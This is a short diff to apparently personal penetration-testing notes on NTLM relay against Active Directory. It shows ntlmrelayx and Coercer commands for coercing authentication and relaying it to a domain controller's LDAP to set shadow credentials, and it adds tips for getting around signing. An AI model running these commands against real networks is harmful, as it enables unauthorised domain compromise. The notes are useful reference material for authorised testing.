@@ -155,6 +155,8 @@ ntlmrelayx.py -6 -t ldaps://dc01.domain.local -smb2support \
 ```bash
 # Force target to authenticate to your Kali box, relay to DC's LDAP
 # Coercer triggers auth from target → ntlmrelayx relays to DC
+# SMB → LDAP normally fails on signing: use HTTP coercion (WebClient running), or --remove-mic on an unpatched target
+# See [[Tools/Lateral Movement/PetitPotam]] → What to do with the authentication
 
 ntlmrelayx.py -t ldap://dc01.domain.local -smb2support --shadow-credentials
 coercer coerce -t 192.168.1.50 -l KALI-IP -u user -p Password -d domain.local
@@ -194,5 +196,5 @@ coercer coerce -t 192.168.1.50 -l KALI-IP -u user -p Password -d domain.local
 ---
 
 *Created: 2026-03-06*
-*Updated: 2026-09-23*
+*Updated: 2026-12-22*
 *Model: claude-opus-5*
